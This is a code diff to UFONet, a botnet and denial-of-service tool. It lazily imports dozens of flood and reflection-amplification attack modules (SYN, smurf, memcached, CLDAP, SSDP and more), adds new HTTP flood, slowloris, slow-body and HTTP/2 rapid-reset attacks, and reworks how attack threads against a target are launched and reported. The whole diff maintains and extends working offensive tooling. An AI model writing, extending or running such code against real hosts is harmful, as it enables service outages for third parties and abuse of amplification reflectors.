@@ -15,15 +15,6 @@ import urllib.request, urllib.error, urllib.parse
 
 from urllib.parse import urlparse
 from core._target import target_host_port
-try:
-    from Cryptodome.Cipher import AES
-except ImportError:
-    from core._ensure import ensure
-    _m = ensure('Cryptodome.Cipher', 'pycryptodomex')
-    if _m is None:
-        print("\n[Error] Something wrong with -crypto- libs... Aborting!\n")
-        sys.exit()
-    from Cryptodome.Cipher import AES
 from uuid import getnode
 from random import randrange, shuffle
 from .options import UFONetOptions
@@ -33,46 +24,82 @@ from .zombie import Zombie
 from .doll import Doll
 from core.tools.inspector import Inspector
 from core.tools.abductor import Abductor
-from core.tools.ufoscan import UFOSCAN
 from core.mods.loic import LOIC
 from core.mods.loris import LORIS
-from core.mods.ufosyn import UFOSYN
-from core.mods.spray import SPRAY
-from core.mods.smurf import SMURF
-from core.mods.xmas import XMAS
 from core.mods.nuke import NUKE
-from core.mods.tachyon import TACHYON
-from core.mods.monlist import MONLIST
-from core.mods.sniper import SNIPER
-from core.mods.memcached import MEMCACHED
-from core.mods.chargen import CHARGEN
-from core.mods.cldap import CLDAP
-from core.mods.ssdp import SSDP
-from core.mods.qotd import QOTD
-from core.mods.tftp import TFTP
-from core.mods.wsdisco import WSDISCO
-from core.mods.coap import COAP
-from core.mods.mssql import MSSQL
 from core.mods.rapidreset import RAPIDRESET
-from core.mods.middlebox import MIDDLEBOX
 from core.mods.slowread import SLOWREAD
 from core.mods.goldeneye import GOLDENEYE
-from core.mods.finflood import FINFLOOD
-from core.mods.arms import ARMS
-from core.mods.plex import PLEX
-from core.mods.netbios import NETBIOS
-from core.mods.ripv1 import RIPV1
-from core.mods.ufoack import UFOACK
-from core.mods.uforst import UFORST
-from core.mods.droper import DROPER
-from core.mods.overlap import OVERLAP
-from core.mods.pinger import PINGER
-from core.mods.ufoudp import UFOUDP
-from core.mods.fraggle import FRAGGLE
-from core.mods.sackpanic import SACKPANIC
-from core.mods.getbulk import GETBULK
 from core.mods.rudy import RUDY
 from core.mods.pipeline import PIPELINE
+from core.mods.httpflood import HTTPFLOOD
+from core.mods.slowloris import SLOWLORIS
+from core.mods.rudy_slow import RUDYSLOW
+from core.mods.http2_rapid import HTTP2RAPID
+
+
+class _LazyMod(object):
+    """Defer an attack-module import until that module is actually selected.
+
+    Several attack modules depend on an optional package (scapy).  Importing
+    them eagerly aborted the whole tool -- even for features that do not need
+    them -- whenever that package was missing.
+    """
+
+    def __init__(self, module_name, class_name):
+        self._module_name = module_name
+        self._class_name = class_name
+        self._class = None
+
+    def _load(self):
+        if self._class is None:
+            import importlib
+            try:
+                module = importlib.import_module(self._module_name)
+            except SystemExit:
+                raise RuntimeError(
+                    "the %s module requires an optional package that is not "
+                    "installed" % self._class_name
+                )
+            self._class = getattr(module, self._class_name)
+        return self._class
+
+    def __call__(self, *args, **kwargs):
+        return self._load()(*args, **kwargs)
+
+
+UFOSCAN = _LazyMod('core.tools.ufoscan', 'UFOSCAN')
+UFOSYN = _LazyMod('core.mods.ufosyn', 'UFOSYN')
+SPRAY = _LazyMod('core.mods.spray', 'SPRAY')
+SMURF = _LazyMod('core.mods.smurf', 'SMURF')
+XMAS = _LazyMod('core.mods.xmas', 'XMAS')
+TACHYON = _LazyMod('core.mods.tachyon', 'TACHYON')
+MONLIST = _LazyMod('core.mods.monlist', 'MONLIST')
+SNIPER = _LazyMod('core.mods.sniper', 'SNIPER')
+MEMCACHED = _LazyMod('core.mods.memcached', 'MEMCACHED')
+CHARGEN = _LazyMod('core.mods.chargen', 'CHARGEN')
+CLDAP = _LazyMod('core.mods.cldap', 'CLDAP')
+SSDP = _LazyMod('core.mods.ssdp', 'SSDP')
+QOTD = _LazyMod('core.mods.qotd', 'QOTD')
+TFTP = _LazyMod('core.mods.tftp', 'TFTP')
+WSDISCO = _LazyMod('core.mods.wsdisco', 'WSDISCO')
+COAP = _LazyMod('core.mods.coap', 'COAP')
+MSSQL = _LazyMod('core.mods.mssql', 'MSSQL')
+MIDDLEBOX = _LazyMod('core.mods.middlebox', 'MIDDLEBOX')
+FINFLOOD = _LazyMod('core.mods.finflood', 'FINFLOOD')
+ARMS = _LazyMod('core.mods.arms', 'ARMS')
+PLEX = _LazyMod('core.mods.plex', 'PLEX')
+NETBIOS = _LazyMod('core.mods.netbios', 'NETBIOS')
+RIPV1 = _LazyMod('core.mods.ripv1', 'RIPV1')
+UFOACK = _LazyMod('core.mods.ufoack', 'UFOACK')
+UFORST = _LazyMod('core.mods.uforst', 'UFORST')
+DROPER = _LazyMod('core.mods.droper', 'DROPER')
+OVERLAP = _LazyMod('core.mods.overlap', 'OVERLAP')
+PINGER = _LazyMod('core.mods.pinger', 'PINGER')
+UFOUDP = _LazyMod('core.mods.ufoudp', 'UFOUDP')
+FRAGGLE = _LazyMod('core.mods.fraggle', 'FRAGGLE')
+SACKPANIC = _LazyMod('core.mods.sackpanic', 'SACKPANIC')
+GETBULK = _LazyMod('core.mods.getbulk', 'GETBULK')
 
 DEBUG = False # use 'True' for detailed traceback
 
@@ -213,6 +240,8 @@ class UFONet(object):
             ("    |-> PLEX       |-> NETBIOS",                 ""),
             ("    |-> RIPV1      |-> MIDDLEBOX",               ""),
             ("    |-> SACKPANIC  |-> GETBULK",                 ""),
+            ("    |-> HTTPFLOOD  |-> SLOWHEADERS",             ""),
+            ("    |-> SLOWBODY   |-> HTTP2BURST",              ""),
             ("",                                               ""),
         ]
         alien = [
@@ -660,7 +689,11 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             text = str(input("-> Enter TEXT: "))
             input_key = str(input("\n-> Enter KEY: "))
             key = base64.b64encode(input_key.encode('utf-8')).decode('utf-8')
-            c = Cipher(key, text)
+            try:
+                c = Cipher(key, text)
+            except RuntimeError as exc:
+                print("\n[Error] [AI] " + str(exc) + " -> [Aborting!]\n")
+                sys.exit(1)
             msg = c.encrypt()
             msg = msg.decode('utf-8')
             c.set_text(msg)
@@ -777,21 +810,31 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
         # mod-only target: -m takes precedence over -a, and forces exit after firing (no zombie flow)
         _mod_target = getattr(options, 'mod_target', None)
         _attack_target = _mod_target or options.target
+        _extra_attack_names = (
+            "fraggle", "tachyon", "monlist", "smurf", "sniper", "memcached",
+            "chargen", "cldap", "ssdp", "qotd", "tftp", "wsdisco", "coap",
+            "mssql", "middlebox", "sackpanic", "getbulk", "arms", "plex",
+            "netbios", "ripv1", "spray", "finflood", "droper", "overlap",
+            "pinger", "ufoudp", "dbstress", "loic", "loris", "slowread",
+            "goldeneye", "rapidreset", "ufosyn", "xmas", "nuke", "ufoack",
+            "uforst", "rudy", "pipeline", "http_flood", "slow_headers",
+            "slow_body", "http2_burst",
+        )
+        _extras_present = any(
+            getattr(options, _name, None) is not None
+            for _name in _extra_attack_names
+        )
+        if _extras_present and not _attack_target:
+            self.banner()
+            print("\n[Error] [AI] Extra attack selected but no target was provided -> [Aborting!]")
+            print("[Info] [AI] Use -m 'http://target.example' with the attack, or -a for botnet mode.\n")
+            sys.exit(2)
         _mods_fired = []
         _mods_skipped = []
         _banner_shown = False
         _zombie_thread = None
         _zombie_thread_started = False
-        if options.target and not _mod_target and any([
-            options.loic, options.loris, options.ufosyn, options.spray, options.smurf,
-            options.fraggle, options.xmas, options.ufoack, options.uforst, options.droper,
-            options.overlap, options.pinger, options.ufoudp, options.nuke, options.tachyon,
-            options.monlist, options.sniper, options.dbstress,
-            options.memcached, options.chargen, options.cldap, options.ssdp, options.qotd,
-            options.tftp, options.wsdisco, options.coap, options.mssql, options.middlebox,
-            options.finflood, options.arms, options.plex, options.netbios, options.ripv1,
-            options.rapidreset, options.slowread, options.goldeneye,
-        ]):
+        if options.target and not _mod_target and _extras_present:
             try:
                 from core._botnet import is_placeholder as _is_ph
                 _zombies_parallel = self.extract_zombies() or []
@@ -820,16 +863,6 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                 if DEBUG:
                     traceback.print_exc()
         if _mod_target:
-            _extras_present = any([
-                options.loic, options.loris, options.ufosyn, options.spray, options.smurf,
-                options.fraggle, options.xmas, options.ufoack, options.uforst, options.droper,
-                options.overlap, options.pinger, options.ufoudp, options.nuke, options.tachyon,
-                options.monlist, options.sniper, options.dbstress,
-                options.memcached, options.chargen, options.cldap, options.ssdp, options.qotd,
-                options.tftp, options.wsdisco, options.coap, options.mssql, options.middlebox,
-                options.finflood, options.arms, options.plex, options.netbios, options.ripv1,
-                options.rapidreset, options.slowread, options.goldeneye,
-            ])
             if not _extras_present:
                 self.banner()
                 print('='*55)
@@ -896,13 +929,19 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                 _file = _v2_raw_files.get(_flag)
                 if _file and not _has_real(_file):
                     _mods_skipped.append(_flag)
-                    _cls().attacking(_attack_target, _rounds)
                     continue
                 _mods_fired.append(_flag)
                 if not _banner_shown:
                     self.banner()
                     _banner_shown = True
-                _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds))
+                try:
+                    _instance = _cls()
+                except Exception as exc:
+                    _mods_fired.remove(_flag)
+                    _mods_skipped.append(_flag)
+                    print("[Error] [AI] [" + _label + "] not started: " + str(exc))
+                    continue
+                _t = threading.Thread(target=_instance.attacking, args=(_attack_target, _rounds))
                 _t.daemon = True
                 _t.start()
                 _v2_threads.append((_flag, _t))
@@ -926,14 +965,117 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                 if not _banner_shown:
                     self.banner()
                     _banner_shown = True
+                try:
+                    _instance = _cls()
+                except Exception as exc:
+                    _mods_skipped.append(_flag)
+                    print("[Error] [AI] [" + _label + "] not started: " + str(exc))
+                    continue
                 if _label == 'GOLDENEYE':
-                    _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds, options.proxy))
+                    _t = threading.Thread(target=_instance.attacking, args=(_attack_target, _rounds, options.proxy))
                 else:
-                    _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds))
+                    _t = threading.Thread(target=_instance.attacking, args=(_attack_target, _rounds))
                 _t.daemon = True
                 _t.start()
                 _v2_threads.append((_flag, _t))
                 _mods_fired.append(_flag)
+
+        # Native duration-bounded HTTP attacks.  These modules are direct
+        # Python ports and run entirely inside UFONet; there is no external
+        # process, bridge, or framework integration.
+        _native_specs = [
+            (
+                'http-flood',
+                options.http_flood,
+                lambda: HTTPFLOOD(
+                    concurrency=options.http_workers,
+                    timeout=options.http_timeout,
+                    method=options.http_method,
+                    keepalive=options.http_keepalive,
+                    random_params=options.http_random_params,
+                    strict_tls=not options.insecure_tls,
+                    allow_private=options.allow_private,
+                ),
+            ),
+            (
+                'slow-headers',
+                options.slow_headers,
+                lambda: SLOWLORIS(
+                    concurrency=options.http_workers,
+                    timeout=options.http_timeout,
+                    keepalive_interval=options.slow_headers_interval,
+                    strict_tls=not options.insecure_tls,
+                    allow_private=options.allow_private,
+                ),
+            ),
+            (
+                'slow-body',
+                options.slow_body,
+                lambda: RUDYSLOW(
+                    concurrency=options.http_workers,
+                    timeout=options.http_timeout,
+                    content_length=options.slow_body_length,
+                    byte_interval=options.slow_body_interval,
+                    strict_tls=not options.insecure_tls,
+                    allow_private=options.allow_private,
+                ),
+            ),
+            (
+                'http2-burst',
+                options.http2_burst,
+                lambda: HTTP2RAPID(
+                    concurrency=options.http_workers,
+                    timeout=options.http_timeout,
+                    burst_size=options.http2_burst_size,
+                    delay_ms=options.http2_burst_delay,
+                    strict_tls=not options.insecure_tls,
+                    allow_private=options.allow_private,
+                ),
+            ),
+        ]
+        _native_duration = 0
+        _native_failures = {}
+        for _flag, _val, _factory in _native_specs:
+            if _val is None or not _attack_target:
+                continue
+            try:
+                _duration = int(_val)
+            except (TypeError, ValueError):
+                print("[Error] [AI] Invalid duration for --" + _flag + " -> [Skipping!]")
+                continue
+            if _duration < 1 or _duration > 3600:
+                print("[Error] [AI] Duration for --" + _flag + " must be between 1 and 3600 seconds -> [Skipping!]")
+                continue
+            if not _banner_shown:
+                self.banner()
+                _banner_shown = True
+            try:
+                _instance = _factory()
+            except Exception as exc:
+                print("[Error] [AI] Could not prepare --" + _flag + ": " + str(exc))
+                continue
+
+            def _run_native(
+                _attack_flag=_flag,
+                _attack_instance=_instance,
+                _attack_duration=_duration,
+                _attack_target=_attack_target,
+            ):
+                try:
+                    _attack_instance.attacking(_attack_target, _attack_duration)
+                except Exception as exc:
+                    _native_failures[_attack_flag] = type(exc).__name__ + ": " + str(exc)
+                    print("[Error] [AI] --" + _attack_flag + " failed: " + type(exc).__name__ + ": " + str(exc))
+
+            _t = threading.Thread(
+                target=_run_native,
+                name="UFONet-" + _flag,
+            )
+            _t.daemon = True
+            _t.start()
+            _v2_threads.append((_flag, _t))
+            _mods_fired.append(_flag)
+            _native_duration = max(_native_duration, _duration)
 
         _legacy_extras = [
             ('loic',     options.loic,     LOIC,     'http_with_proxy'),
@@ -971,48 +1113,61 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                     self.banner()
                     _banner_shown = True
                 _legacy_fired = True
+            try:
+                _instance = _cls()
+            except Exception as exc:
+                _mods_skipped.append(_flag)
+                print("[Error] [AI] [" + _flag + "] not started: " + str(exc))
+                continue
             if _kind == 'http_with_proxy':
-                _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds, options.proxy))
+                _t = threading.Thread(target=_instance.attacking, args=(_attack_target, _rounds, options.proxy))
             else:
-                _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds))
+                _t = threading.Thread(target=_instance.attacking, args=(_attack_target, _rounds))
             _t.daemon = True
             _t.start()
             _legacy_threads.append(_t)
             _legacy_labels.append(_flag)
             setattr(options, _flag, None)
         _all_threads = list(_v2_threads) + [(_legacy_labels[_i], _t) for _i, _t in enumerate(_legacy_threads)]
-        _legacy_deadline = time.time() + 30
+        # Duration-bounded native modules need their full run time plus a
+        # bounded shutdown grace.  Legacy persistent modules retain their
+        # historical 30-second window.
+        _join_deadline = time.monotonic() + max(30, _native_duration + 15)
         for _flag, _t in _all_threads:
-            _remaining = max(0.1, _legacy_deadline - time.time())
+            _remaining = max(0.0, _join_deadline - time.monotonic())
             _t.join(timeout=_remaining)
         _still_alive = [_flag for _flag, _t in _all_threads if _t.is_alive()]
-        _mods_fired = [_f for _f in _mods_fired if _f not in _still_alive]
+        _mods_done = [_flag for _flag, _t in _all_threads if not _t.is_alive()]
         if _mod_target:
             print("\n" + '='*55)
             print("[Info] [AI] Mod-only mode summary -> [-m " + str(_mod_target) + "]")
             print('='*55)
             print("[Info] [AI] target  : " + str(_mod_target))
             if _mods_fired:
-                print("[Info] [AI] fired   : " + ", ".join(_mods_fired))
+                print("[Info] [AI] launched: " + ", ".join(_mods_fired))
+            if _mods_done:
+                print("[Info] [AI] done    : " + ", ".join(_mods_done))
+            if _still_alive:
+                print("[Info] [AI] running : " + ", ".join(_still_alive) + " -> [persistent connections; stopped after summary]")
+            if _native_failures:
+                print("[Info] [AI] failed  : " + ", ".join(sorted(_native_failures)))
             if _legacy_fired:
                 _done = [l for l in _legacy_labels if l not in _still_alive]
                 if _done:
                     print("[Info] [AI] legacy  : " + ", ".join(_done) + " -> [DONE]")
-                if _still_alive:
-                    print("[Info] [AI] running : " + ", ".join(_still_alive) + " -> [persistent connections; cut after summary]")
             if _mods_skipped:
-                print("[Info] [AI] skipped : " + ", ".join(_mods_skipped) + " -> [empty botnet file or placeholders only]")
+                print("[Info] [AI] skipped : " + ", ".join(_mods_skipped) + " -> [no usable reflector list or missing optional dependency]")
             if not _mods_fired and not _legacy_fired:
-                print("[Info] [AI] result  : no mod fired -> [check Extra(s) values and botnet/*.txt files]")
+                print("[Info] [AI] result  : no mod launched -> [check Extra(s) values and botnet/*.txt files]")
             print('='*55 + "\n")
             sys.stdout.flush()
-            os._exit(0)
+            return
         if _zombie_thread_started:
             _zombie_thread.join(timeout=600)
             if _zombie_thread.is_alive():
                 print("[Info] [AI] zombie attack still running (long-tail) -> [exiting after summary]")
             sys.stdout.flush()
-            os._exit(0)
+            return
         if _legacy_fired and not (options.target or options.target_list or options.testall or options.testoffline or options.test or options.attackme or options.harvest):
             return
 
